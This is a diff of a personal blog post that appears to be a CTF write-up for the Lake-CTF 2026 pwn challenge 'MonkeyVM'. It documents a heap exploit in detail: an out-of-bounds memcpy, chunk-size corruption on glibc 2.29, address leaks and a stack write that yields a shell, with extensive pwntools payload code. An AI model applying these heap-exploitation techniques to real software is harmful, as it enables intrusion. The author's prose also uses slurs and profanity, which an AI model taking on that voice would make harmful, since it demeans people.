@@ -1,5 +1,5 @@
 ---
-title: "[Lake-CTF 2026]-Pwn/MonkeyVM[INCOMPLETE]"
+title: "[Lake-CTF 2026]-Pwn/MonkeyVM[ONLYPICTURELEFT]"
 published: 2026-12-03
 description: " "
 tags: ["stack","VM"]
@@ -7,24 +7,28 @@ category: Interpreter
 ---
 
 ### Overview
-NOTE:This writeup is incomplete TLDR: i was busy authoring challenges for x3ctf and after that comic-con so It'd be really helpful if you extend deadline, so that I can complete this please consider this a humble request.
+<!-- NOTE:This writeup is incomplete TLDR: i was busy authoring challenges for x3ctf and after that comic-con so It'd be really helpful if you extend deadline, so that I can complete this please consider this a humble request. -->
+
 
 Around last week of Novemeber, the semester just finished, along with that me too, but then again I am an EE major, so Idek how to feel at this moment. I took a little break, and then started working on CSAW_ESC challenges, and then travelled to IITKanpur for presentation. Overall it was decent experience, my college's team grabbed 2 out of 3 podiums, and my team's(yuridaisuki) effort's got recognized and we got same prizepool as 3rd place. But it was very tiring, all of this, travelling in this cold weather.
-Now after that I opened twitter for daily consumption of propoganda and ready to harass retarded-politicians and their goons, of my country (ofcourse from alt account), I saw some tweets. First guy tweeted "We are very thrilled to get thrilled in LAKE CTF". Okay, maybe they qualified and went onsite for finals. Second guy below, a chad from habibi-land tweeted, "I never had this much thrill in solving ctf challenges, I was using pen-paper whole time" Okay Okay maybe they qualified too. Then third guy below, quoted the first guy and squirted his thrill all over my tl, and commented "I like this format". Hmmm...
+Now after that I opened twitter for daily consumption of propoganda and ready to harass retarded-politicians and their goons, of my country (ofcourse from alt account), I saw some tweets.
+
+First guy tweeted "We are very thrilled to get thrilled in LAKE CTF". Okay, maybe they qualified and went onsite for finals. Second guy below, a chad from habibi-land tweeted, "I never had this much thrill in solving ctf challenges, I was using pen-paper whole time" Okay Okay maybe they qualified too. Then third guy below, quoted the first guy and squirted his thrill all over my tl, and commented "I like this format". Hmmm...
+
 What is this format that chronically online person like me don't know? I can't be this busy in my studies or some goyim's competition. And Ofcourse my interest in ctf which got awakened for milliseconds, went away with me remembering that I have to author one more pwn challenge for x3ctf.
 
-One more day passed, Then again on twitter I saw the tweet from EPFL saying there is a open writeup competition for LakeCTF 2026, and what is the prize? A PAIR OF CAT EARS!!!!!!!
+One more day passed, Then again on twitter I saw the tweet from EPFL saying there is a open writeup competition for LakeCTF 2026, and what is the prize? ```A PAIR OF CAT EARS!!!!!!!```
 And here I am writing this blog(ofcourse after cooking for x3ctf meow).
 So some basic things about binary :)
 ```md
 gef> checksec
------------------------------------------------------ Basic information -----------------------------------------------------
+----------------------------------------------------- Basic information
 Canary                                  : Enabled (value: 0x85cdde00)
 NX                                      : Enabled
 PIE                                     : Enabled
 RELRO                                   : Full RELRO
 Fortify                                 : Found
---------------------------------------------------- Additional information ---------------------------------------------------
+--------------------------------------------------- Additional information
 Static/Dynamic                          : Static-PIE
 Symbol                                  : Found
 Debuginfo                               : With debuginfo
@@ -113,7 +117,6 @@ So first of all it does some religious buffering and then some debugging with pr
 
 ```
 Above snippet is from mmap manpage
-TODO: use case here
 
 Then  the process is forked and the child process starts with prompting user to input in prog.
 ```c
@@ -179,8 +182,7 @@ void disable_syscalls() {
   }
 }
 ```
-TODO: explain this
-
+In short, there is no syscall allowed.
 and next we have ```process_prog()```.
 
 ```c
@@ -339,70 +341,7 @@ void process_ins(state_t *state, ins_t *prog, int32_t pc) {
 }
 
 ```
-Now this is all the instruction case and what is happening in it. It's self explanatory i think. a pointer contains operand address and b(assuming) contains operand_value.
-I am going to try something which is new to me: ASCII ART to explain this.
-TODO:remove the debug
-The ```ins``` variable stores the address of prog[pc], okay sorry i am doing shit now, i'll clean it.
-size of ins_t ->0x14
-size of opcode_t ->0x18
-size of operand_t ->0x8
-
-|                                      |
-|opcode_t op| operand_t a | operand_t b|
-|                                      |
-So above is prog memory structure for any pc.
-Honestly at this point, I felt like no ```get_operand_value``` and ```get_operand_addr``` is not self explanatory. cuz IMM-IMM case is simple, but what about REG and MEM case. and what if there is no bound check in any of these cases ?
-```c
-
-int32_t get_operand_value(state_t *state, operand_t *operand) {
-  int32_t *addr = NULL;
-
-  if (operand->type == IMM) {
-    return operand->value;
-  }
-
-  addr = get_operand_addr(state, operand);
-
-  if (!addr) {
-    DIE("operand null deref");
-  }
-
-  return *addr;
-}
-
-
-```
-This is the ```get_operand_value```.
-```c
-
-int32_t *get_operand_addr(state_t *state, operand_t *operand) {
-
-  size_t idx = (size_t)operand->value;
-
-  if (operand->type != MEM && operand->type != REG && operand->type != IMM) {
-    DIE("invalid operand type");
-  }
-
-  if (operand->type == MEM && state->data_size > DATA_MAX_SIZE) {
-    DIE("memory corruption");
-  }
-
-  if (operand->type == REG && idx < N_REGS) {
-    return &state->regs[idx];
-  }
-
-  if (operand->type == MEM && state->data &&
-      state->data_size >= sizeof(int32_t) &&
-      idx <= state->data_size - sizeof(int32_t)) {
-    return (int32_t *)&state->data[idx];
-  }
-
-  return NULL;
-}
-```
-this is ```get_operand_addr```.
-```get_operand_value``` has just one extra case for IMM, I mean it's pretty logical that a can't be IMM, otherwise MOV will fault, and with one leak we control everything.
-Now it's clear, if the operand type is REG, then state->regs[idx] and if it's MEM then data pointer(one allocated initally by handle_brk).
+if the operand type is REG, then state->regs[idx] and if it's MEM then data pointer(one allocated initally by handle_brk).
 Okay now it's time for ```handle_sys``` analysis.
 ```c
 void handle_sys(state_t *state, operand_t *a, operand_t *b) {
@@ -429,17 +368,545 @@ void handle_sys(state_t *state, operand_t *a, operand_t *b) {
                                                // is less than size of a_addr.
 }
 ```
-After seeing this code, I sighed and looked at the fan above in my room, as the TODO:day-night had arrived, where  I no longer needed to rely on chatbots for hunting the bugs, or was it just an affirmative-cope of my shitty code writing skills, only me at that moment knew.
+After seeing this code, I sighed and looked at the fan above in my room, as the night had arrived, where  I no longer needed to rely on chatbots for hunting the bugs, or was it just an affirmative-cope of my shitty code writing skills, only me at that moment knew.
 Looking at the both ```memcpy```, it's pretty clear that there is an OOB. and the only problem left is how to trigger and exploit it?.
 After this breakthrought whoo lsgo; I lost concentration and slept.
 
-Looking at the code, To trigger handle_brk, we have to mov proper sys_args to a_addr, so that first memcpy do its work and then after some checks we get another memcpy. and looking again at the source code, I think there's a hidden bomb in this loc.
-```c
+Looking at the code, To trigger handle_brk, we have to mov proper sys_args to a_addr, so that first memcpy do its work and then after some checks we get another memcpy.
 
-  if (state->data) {
-    memcpy(data, state->data, state->data_size);
-    free(state->data);
-  }
+now the second interesting syscall is ```handle_abort```, so it should abort right ?
+So idt it can be used for exploitation purpose.
+
+### Exploitation
+
+FUTURE: Oooof, what a challenge, I must say, either I have skill issue or this challenge is just straight-up hard. Took me 2 days to exploit and I was on the verge of crying ngl!
+
+I took too long to exploit, and almost felt-like kwisatchz-haderach seeing all the most probable feature and only one path leads to RCE lmao.
+As this program is of 400 loc, I mean I can't say I was able to digest this fully. But for exploiting this long program, we only need to know where is ```malloc``` and ```free```, but this challenge is kinda good so we need to know where is ```memset``` and ```memcpy```.
+
+As ASLR is enabled, so we need leak. Now we need ```vdso```,```elf```,```stack``` and ```heap``` leak.
+And for debugging, I made this helper script, and connected gdb with child process.
+NOTE: libc is pretty old, so I gotta bang my head so that it can work. Initially, I wanted to raw dog memory in my head, but I failed miserably.
+
+
+```python
+from pwn import *
+from pwnlib.util.proc import children
+import os
+
+context.binary = ELF("./chal")
+context.log_level = "debug"
+context.gdb_binary = 'gdb-multiarch'
+# pwntools otherwise leaves GDB's init-file choice implicit. Load the GEF
+# configuration explicitly so its `vis` and `vmmap` commands exist in attach.
+context.gdbinit = os.path.expanduser("~/.gdbinit")
+io = process("./chal")
+
+io.recvuntil(b"prog> ")
+
+child_pid = children(io.pid)[0]
+
+log.info(f"Parent PID: {io.pid}")
+log.info(f"Child PID: {child_pid}")
+
+gdb.attach(child_pid, gdbscript="""
+    set architecture i386
+    set pagination off
+    gef config libc.assume_version (2,29)
+    vmmap -n
+    # b process_prog
+    b *process_ins+0x9f
+    # break *handle_brk+304
+    # b handle_sys
+
+""")
+
+
+
+ABORT = 1
+BRK = 45
+
+ADD = 0
+SUB = 1
+MUL = 2
+MOV = 3
+SYS = 4
+XOR = 5
+LSR = 6
+
+
+IMM = 0
+REG = 1#inside state
+MEM = 2#pointer inside state
+
+# SYS  = [ABORT,BRK]
+# OPCODE = [ADD,SUB,MUL,MOV,SYS,XOR,LSR]
+# TYPE = [IMM,REG,MEM]
+
+
+def add(a_type,a_value,b_type,b_value):
+    return p32(ADD)+p32(a_type)+p32(a_value)+p32(b_type)+p32(b_value)#20 bytes
+
+def mov(a_type,a_value,b_type,b_value):
+    return p32(MOV)+p32(a_type)+p32(a_value)+p32(b_type)+pack(b_value)
+
+def brk(a_type,a_value,b_type,b_value):
+    return p32(SYS)+p32(a_type)+p32(a_value)+p32(b_type)+p32(b_value)
+#a->address
+#b->idk maybe for storing output
+
+def sub(a_type,a_value,b_type,b_value):
+    return p32(SUB)+p32(a_type)+p32(a_value)+p32(b_type)+pack(b_value)
+
+def abort(a_type,a_value,b_type,b_value):
+    return p32(SYS)+p32(a_type)+p32(a_value)+p32(b_type)+p32(b_value)
+
+
+
+def invalid(a_type,a_value,b_type,b_value):
+    return p32(0x10)+p32(a_type)+p32(a_value)+p32(b_type)+p32(b_value)
+
+
 
 ```
-If state->data is not null, then it will be freed.
+gef helped me in seeing all the memory structure for structs(ptype/o) command, and after that I made all this helper script.
+
+So we need to know what primtive we have before we can go exploiting.
+TODO:handle_sys_pic1
+
+```c
+
+  sys_args.out = f (state, &sys_args);         // no check here
+  memcpy (a_addr, &sys_args, sizeof sys_args); // what if the size of sys_args
+                                               // is less than size of a_addr.
+}
+```
+This line in ```handle_sys``` is pretty much discussed.
+```c
+
+  if (operand->type == MEM && state->data &&
+      state->data_size >= sizeof(int32_t) &&
+      idx <= state->data_size - sizeof(int32_t)) {
+    return (int32_t *)&state->data[idx];
+  }
+```
+See this line in ```get_operand_addr```, the ```idx``` is getting checked for only ```sizeof(int32_t)``` bytes, but in ```memcpy```, third argument is ```sizeof sys_args```, which is of 0x24 bytes.
+
+As f here is ```handle_brk```(we ignore other one), the output can be used to overwrite ```size``` of next chunk.
+So if size can be corrupted, and libc is 2.29(no safe linking) we can get overlapping chunk and from there, UAF.
+
+```c
+int handle_brk(state_t *state, sys_args_t *sys_args) {
+  int32_t amount = sys_args->args[0].value;
+  size_t data_size = state->data_size + amount;
+  size_t tmp_data_size = data_size;
+  char *data = NULL;
+
+  if (data_size > DATA_MAX_SIZE) {
+    amount -= (data_size - DATA_MAX_SIZE);
+    data_size = DATA_MAX_SIZE;
+  }
+
+  if (data_size < DATA_MIN_SIZE) {
+    state->data = NULL;
+    state->data_size = 0;
+    return 0;
+  }
+
+  if (data_size <= state->data_size) {
+    state->data_size = data_size;
+    return amount; // weird behaviour cuz why its returning negative value
+  }
+
+  data = malloc(data_size);
+  memset (data, 0, data_size); // allocate new buffer and null them
+                               // but 8 bytes uninitialized data hopebait
+
+  if (!data) {
+    DIE("malloc failed");
+    return 0;
+  }
+
+  if (state->data) {
+      memcpy (data, state->data,
+              state->data_size); // ouch no vuln //on a second thought there is
+                                 // a vuln what if state->data_size>data_size
+                                 // but noooooooo
+      free (state->data);
+  }
+
+  state->data = data;
+  state->data_size = data_size;
+  return amount;
+}
+
+```
+This function is beauty on its own, the way it is written, my heart-under-blade.
+TODO:pic2
+I'll explain it loosely. So whenever there is a ````data``` chunk ```malloced``` of ```data_size```, this ```data``` pointer in ```struct state``` is updated but see when this is updated in handle_brk, at the last. And data_size is updated too.
+
+Before that ```memset``` zeroes the ```data``` and memcpy copies old data to new data chunk. After that old pointer is freed, only if there is no NULL.
+And ofcourse we control the data_size, But the idx is not so loosely bound, so don't get BIG OOB.
+So this is all we got, we can change next chunk size.
+
+```python
+
+
+payload = mov(REG,0x0,IMM,0x10)
+payload+=add(REG,0x0,IMM,0x10)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1e0)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x21)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x10)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x10)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+```
+TODO:pic3
+so First I setup some chunk.
+TODO:pic4
+
+The ```0x411 size``` chunk is ```state``` struct.
+My plan is to corrupt the size of chunk below 0x21 size, to fake_size.
+```python
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,-0x223)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1)
+payload+=brk(REG,0x1,REG,0x4)
+# #okay here we malloced the 0x21 size chunk
+
+```
+
+```python
+payload+=mov(MEM,0x8,IMM,BRK)
+payload+=mov(MEM,0x8+0x4,IMM,IMM)
+payload+=mov(MEM,0x8+0x8,IMM,0x240)
+payload+=brk(MEM,0x8,REG,0x4)
+
+```
+Now the size 0x201 will be overwritten by size 0x240. But the free list still sees the size as 0x200.
+SO to get this 0x240 chunk into free list, we malloc 0x200 chunk and then malloc another chunk, so that it will be freed and will go into 0x240 sized free list.
+TODO:pic5
+
+
+```python
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,-0x70)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x8)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x28)
+payload+=brk(REG,0x1,REG,0x4)
+
+payload+=mov(MEM,0x1fc,IMM,0x221)
+
+#plus the size
+#malloc free back and forth to get fake size chunk into free list
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x20)
+payload+=brk(REG,0x1,REG,0x4)
+#okay we made it
+#fuck the author
+
+```
+
+TODO:pic6
+So after reducing the (allocated)size to ```0x220```, we malloced the below the ```fake_size``` chunk and then when we increase the size again the fake size chunk which was in fake size free list, gets allocated, but guess what that chunk is not the real-sized so we get some overlapping chunks.
+And as previous chunk is freed, and which is in the allocated chunk we get the heap leak pretty easily.
+
+After the heap leak, we need elf, stack and vdso leak.
+So the real dilemma arrived to me here, for elf leak we need 0x420 sized chunk, and as stack and vdso pointers were above the ```state``` chunk and ```data_size``` can't be negative, so for that I need to control the data pointer.
+But If I allocated 0x420 chunk, that will be allocated below.
+So I went to allocate chunk between the BIGASS state, so that I can control the ```state->data_size```, and get the libc leak.
+
+```python
+
+
+payload+= mov(REG,0x30,MEM,0x204)
+payload+=mov(MEM,0x1fc,IMM,0x231)
+
+#change the size to 0x231
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,-0x21)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1)
+payload+=brk(REG,0x1,REG,0x4)
+#insert into free list by mallocing huehue
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x20)
+payload+=brk(REG,0x1,REG,0x4)
+
+#we can now change one pointer and get 0x230 chunk size on state
+
+#add in the pointer
+
+#oh fuck forgot about a libc pointer
+#okay i turn now good luck everybody
+
+
+# gef> p *state
+# $7 = {
+#   data = 0x5836b720 "",
+#   regs = {
+#     [0x0] = 0x20,
+#     [0x1] = 0x2d,
+#     [0x2] = 0x0,
+#     [0x3] = 0x20,
+#     [0x4] = 0x0,
+#     [0x5] = 0x0,
+#     [0x6] = 0x1,
+#     [0x7] = 0x0 <repeats 41 times>,
+#     [0x30] = 0x5836ad50,
+#     [0x31] = 0x0 <repeats 207 times>
+#   },
+#   data_size = 0x239
+# }
+# gef>
+```
+TODO:pic7
+As you can see in previous image, The 0x230 sized chunk did not have any fd pointer, so we really did not control any allocations, but then I allocated some chunk and repeated the process so that we get the 0x240 sized chunk with fd of 0x230 sized chunk in control.
+
+```python
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x240)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,-0x150)#so that consolidation does not happen with wilderness
+payload+=brk(REG,0x1,REG,0x4)
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,-0x100)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x10)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+#fix the size so that free doen't crash
+#idk why randomly bins go brrr
+
+#do arithmetic
+#see if reg[0x30] is safe
+#do heap base
+#need sub
+
+#only allocate there where we control the size field so that free doesn't pose a problem
+
+#time for libc leak increase the data size
+
+
+payload+=sub(MEM,0x200,IMM,0x8a0)
+#now malloc in between state to control
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,-0x12)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1)
+payload+=brk(REG,0x1,REG,0x4)
+
+
+
+payload+=mov(REG,0x1,IMM,BRK)
+payload+=mov(REG,0x2,IMM,IMM)
+payload+=mov(REG,0x3,IMM,0x1)
+payload+=brk(REG,0x1,REG,0x4)
+
+#change state->data_size
+payload+=mov(MEM,0x224,IMM,0x20000)
+
+#mov libc to reg
+payload+=mov(REG,0x2f,MEM,0x11b0)
+payload+=mov(REG,0x76,IMM,0x231)
+```
+TODO:pic8
+
+so we have increased the data_size, and leaked the libc(elf).
+After this we need to get stack and vdso, but both are above struct, and we need to control the data pointer, but we can't directly allocate above state and then change the data pointer. The real problem comes here, ```free```. If we change the pointer of ```state->data``` to some pointer which points to vdso, we can get the ```leak```, but then we need to control the state->data again for rop chain. So we need one arb read and one arb write.
+
+Now here comes beautiful ```handle_brk``` code, if the state->data is nulled, it will not free, and when it is nulled? After ```malloc & memset```. So after changing pointer to arb-read, we have to malloc the ```state``` struct so that we can avoid free shit. As the update code for data and data_size is at last, no matter what shitfuckery we do using malloc and free, data and data_size can be predicted very easily.
+
+```python
+
+#fake size so that free doesn't crash and next we need to control state->data
+#230 will be good to go
+
+#change the pointer with register and then malloc above the state->data
+#from there change the pointer one time and get both vdso and stack leak
+
+payload+=sub(MEM,0x250,IMM,0x1120)
+payload+=mov(MEM,0x224,IMM,0x231)
+
+#we also have to fix the state->data_size :(
+payload+=mov(REG,0x8,IMM,BRK)
+payload+=mov(REG,0x9,IMM,IMM)
+payload+=mov(REG,0xa,IMM,0x7)
+payload+=brk(REG,0x8,REG,0x4)
+
+
+
+payload+=mov(REG,0x8,IMM,BRK)
+payload+=mov(REG,0x9,IMM,IMM)
+payload+=mov(REG,0xa,IMM,0x1)
+payload+=brk(REG,0x8,REG,0x4)
+#this should allocate above state->data
+#plant any size upon state
+
+#predict the future
+
+#0x70 bytes would be great
+
+
+
+#chnage the register to malloc on
+
+#we have to free the state chunk first
+
+
+#malloc in between state chunk with  size 0x231 and change the pointer so it can free state chunk
+
+
+payload+=mov(MEM,0x22c,IMM,0x71)
+payload+=add(MEM,0x230,IMM,0x230)
+
+
+
+#do not allocate between the chunk
+#allocate above the chunk so that state->data can be controlled
+#change the pointer using register
+
+
+payload+=sub(REG,0x77,IMM,0x848)
+
+#now if we malloc 0x228 one time we will get in between state chunk and state chunk will be freed
+#now again if we malloc 0x228+0x1 we will  get above state chunk and state->data will be zeroed and no free this time
+#but state->data will be our above malloced chunk
+# we can change that to get vdso and stack leak
+#then malloc 0x70 chunk to get arb write one time
+
+
+
+payload+=mov(REG,0xa,IMM,-0x12)
+payload+=brk(REG,0x8,REG,0x4)
+
+
+payload+=mov(REG,0xa,IMM,0x1)
+payload+=brk(REG,0x8,REG,0x4)
+
+
+payload+=mov(REG,0xa,IMM,0x1)
+payload+=brk(REG,0x8,REG,0x4)
+
+#malloc above the state chunk
+
+#now change state->data to point to get leak
+
+payload+=sub(MEM,0x218,IMM,0x888)
+payload+= mov(REG,0x31,MEM,0x0)#vdso
+payload+=mov(REG,0x32,MEM,0x70)#stack
+```
+
+TODO:pic 9
+This is the memory mapping of state, to get the 0x70 chunk of state(fake size one), we have to jump back and forth, and for that I used the chunk which was used for corrupting data_size for libc leak, as I can control the UAF using register.
+TODO:pic 10
+
+After this we got all the leak, now as we already had the ```state``` in 0x70 free list, we change the size to 0x70 and allocate that chunk. After memset, free will not be triggered, and state->data will point to itself. We can use that to arbitary write on stack. As there is no syscall allowed, we need to use ```int 0x80``` from vdso, so that we can get shell.
+Now I increased the instruction  count to 0x100,so that ```process_prog``` can return and we get shell yay:)
+
+The attachment and script: [here]()
+
+### Aftermath
+Honestly It was pretty cool challenge, I am pretty tired from getting ragebaited by this challenge, So I can't explain properly but my solve scripts has all the comments you need.
